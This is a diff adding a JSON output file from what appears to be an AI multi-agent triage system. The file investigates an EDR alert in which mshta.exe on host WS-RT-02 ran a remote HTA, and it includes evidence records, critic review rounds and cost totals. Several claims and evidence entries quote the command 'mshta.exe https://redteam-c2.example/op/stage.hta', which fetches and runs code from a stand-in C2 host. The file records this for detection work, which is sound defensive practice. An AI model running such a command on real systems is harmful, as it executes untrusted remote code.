@@ -1,0 +1,305 @@
+{
+ "alert_id": "FRESH-03",
+ "model": "gemini-3.5-flash-lite",
+ "error": null,
+ "severity_policy": "v2",
+ "severity_ceiling": {
+  "level": "high",
+  "reason": "strongest behavior: lolbin_execution; no impact or hands-on activity shown"
+ },
+ "policy_clamped": false,
+ "report": {
+  "alert_id": "FRESH-03",
+  "severity": "high",
+  "summary": "Alert FRESH-03 reports that mshta.exe fetched and ran a remote HTA over HTTPS, as reported by the alerting tool (AL-1). Process tracking shows explorer.exe spawning mshta.exe with a remote command line referencing an external domain (LN-2, LN-6).",
+  "claims": [
+   {
+    "text": "The alerting tool reported that mshta executed a remote HTA (AL-1).",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "Process explorer.exe (pid 2000) spawned mshta.exe (pid 4400) as user CORP\\redteam-op2 with command line 'mshta.exe https://redteam-c2.example/op/stage.hta' (LN-6).",
+    "evidence_ids": [
+     "LN-6"
+    ]
+   },
+   {
+    "text": "Pid 4400 established an outbound connection to external IP 198.51.100.240 on port 443 (LN-3, LN-6).",
+    "evidence_ids": [
+     "LN-3",
+     "LN-6"
+    ]
+   },
+   {
+    "text": "Domain redteam-c2.example was previously associated with alert PA-2026-1030, resolved as a benign true positive (TI-2).",
+    "evidence_ids": [
+     "TI-2"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1218.005",
+    "name": "Mshta",
+    "tactic": "stealth",
+    "evidence_ids": [
+     "LN-2",
+     "LN-6",
+     "TI-1"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Verify if host WS-RT-02 is currently participating in an authorized red-team exercise matching engagement ENG-2026-RT3.",
+   "Isolate host WS-RT-02 if unauthorized activity is suspected.",
+   "Review process execution history and parent-child relationships for user CORP\\redteam-op2.",
+   "Collect endpoint forensic artifacts around mshta.exe execution and network downloads.",
+   "Tune detection rules for mshta.exe executing remote URLs."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-RT-02: 'mshta executed a remote HTA'. Description: 'mshta.exe fetched and ran an HTA over HTTPS.'",
+    "tags": []
+   },
+   {
+    "id": "LN-6",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 4400 C:\\Windows\\System32\\mshta.exe started by C:\\Windows\\explorer.exe (pid 2000) as user CORP\\redteam-op2; command line 'mshta.exe https://redteam-c2.example/op/stage.hta'; 1 connections to 198.51.100.240:443",
+    "tags": []
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "1 connections to 1 external destination(s): 198.51.100.240:443 (redteam-c2.example) x1 from pid [4400]",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "check_indicator_history",
+    "summary": "domain 'redteam-c2.example' seen in 1 past alert(s): PA-2026-1030 (benign_true_positive, low): mshta ran a remote HTA",
+    "tags": [
+     "past_authorized_activity"
+    ]
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 4400 mshta.exe: mshta running remote or inline script; command line 'mshta.exe https://redteam-c2.example/op/stage.hta'",
+    "tags": [
+     "lolbin_execution"
+    ]
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1218.005 'Mshta' (tactics: stealth)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 2,
+  "policy_notes": []
+ },
+ "report_without_critic": {
+  "alert_id": "FRESH-03",
+  "severity": "high",
+  "summary": "Alert FRESH-03 reports that mshta.exe fetched and ran a remote HTA over HTTPS, as reported by the alerting tool (AL-1). Process tracking shows explorer.exe spawning mshta.exe with a remote command line referencing an external domain (LN-2, LN-6).",
+  "claims": [
+   {
+    "text": "The alerting tool reported that mshta executed a remote HTA (AL-1).",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "Process explorer.exe (PID 2000) spawned mshta.exe (PID 4400) under user CORP\\redteam-op2 with command line 'mshta.exe https://redteam-c2.example/op/stage.hta' (LN-2, LN-6).",
+    "evidence_ids": [
+     "LN-2",
+     "LN-6"
+    ]
+   },
+   {
+    "text": "PID 4400 established an outbound connection to external IP 198.51.100.240 on port 443 (LN-3, LN-6).",
+    "evidence_ids": [
+     "LN-3",
+     "LN-6"
+    ]
+   },
+   {
+    "text": "Domain redteam-c2.example was previously associated with alert PA-2026-1030, resolved as a benign true positive (TI-2).",
+    "evidence_ids": [
+     "TI-2"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1218.005",
+    "name": "Mshta",
+    "tactic": "stealth",
+    "evidence_ids": [
+     "LN-2",
+     "LN-6",
+     "TI-1"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Verify if host WS-RT-02 is currently participating in an authorized red-team exercise matching engagement ENG-2026-RT3.",
+   "Isolate host WS-RT-02 if unauthorized activity is suspected.",
+   "Review process execution history and parent-child relationships for user CORP\\redteam-op2.",
+   "Collect endpoint forensic artifacts around mshta.exe execution and network downloads.",
+   "Tune detection rules for mshta.exe executing remote URLs."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-RT-02: 'mshta executed a remote HTA'. Description: 'mshta.exe fetched and ran an HTA over HTTPS.'",
+    "tags": []
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 4400 mshta.exe: mshta running remote or inline script; command line 'mshta.exe https://redteam-c2.example/op/stage.hta'",
+    "tags": [
+     "lolbin_execution"
+    ]
+   },
+   {
+    "id": "LN-6",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 4400 C:\\Windows\\System32\\mshta.exe started by C:\\Windows\\explorer.exe (pid 2000) as user CORP\\redteam-op2; command line 'mshta.exe https://redteam-c2.example/op/stage.hta'; 1 connections to 198.51.100.240:443",
+    "tags": []
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "1 connections to 1 external destination(s): 198.51.100.240:443 (redteam-c2.example) x1 from pid [4400]",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "check_indicator_history",
+    "summary": "domain 'redteam-c2.example' seen in 1 past alert(s): PA-2026-1030 (benign_true_positive, low): mshta ran a remote HTA",
+    "tags": [
+     "past_authorized_activity"
+    ]
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1218.005 'Mshta' (tactics: stealth)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 0,
+  "policy_notes": []
+ },
+ "check_issues_v0": [],
+ "final_issues": [],
+ "review_log": [
+  {
+   "round": 0,
+   "critic_verdict": "revise",
+   "critic_issues": 1,
+   "check_issues": 0
+  },
+  {
+   "round": 1,
+   "critic_verdict": "revise",
+   "critic_issues": 1,
+   "check_issues": 0
+  },
+  {
+   "round": 2,
+   "critic_verdict": "approve",
+   "critic_issues": 0,
+   "check_issues": 0
+  }
+ ],
+ "delegations": [
+  {
+   "agent": "log_network_analyst",
+   "called": true,
+   "brief": "Investigate process tree, command lines, network connections, and DNS queries for alert FRESH-03 where mshta.exe fetched and ran a remote HTA over HTTPS."
+  },
+  {
+   "agent": "static_analyst",
+   "called": false,
+   "brief": "Skipped because alert contains no file."
+  },
+  {
+   "agent": "threat_intel_analyst",
+   "called": true,
+   "brief": "Map the findings to MITRE ATT&CK techniques and check historical alerts."
+  }
+ ],
+ "ledger_ids": [
+  "AL-1",
+  "LN-1",
+  "LN-2",
+  "LN-3",
+  "LN-4",
+  "LN-5",
+  "LN-6",
+  "TI-1",
+  "TI-2"
+ ],
+ "totals": {
+  "model_calls": 15,
+  "api_calls": 6,
+  "cached_calls": 9,
+  "tool_calls": 20,
+  "input_tokens": 37193,
+  "output_tokens": 3945,
+  "thinking_tokens": 0,
+  "total_tokens": 41138,
+  "estimated_cost_usd": 0.0210204,
+  "wall_time_s": 38.663,
+  "rate_limit_wait_s": 23.6,
+  "errors": 0,
+  "agents": [
+   "intake",
+   "supervisor",
+   "log_network_analyst",
+   "threat_intel_analyst",
+   "check_findings",
+   "report_writer",
+   "check_report",
+   "critic",
+   "route_after_critic",
+   "finalize"
+  ]
+ },
+ "cost": {
+  "reflection_calls": 5,
+  "reflection_tokens": 12100,
+  "calls_by_agent": {
+   "supervisor": 3,
+   "log_network_analyst": 3,
+   "threat_intel_analyst": 3,
+   "report_writer": 3,
+   "critic": 3
+  }
+ }
+}
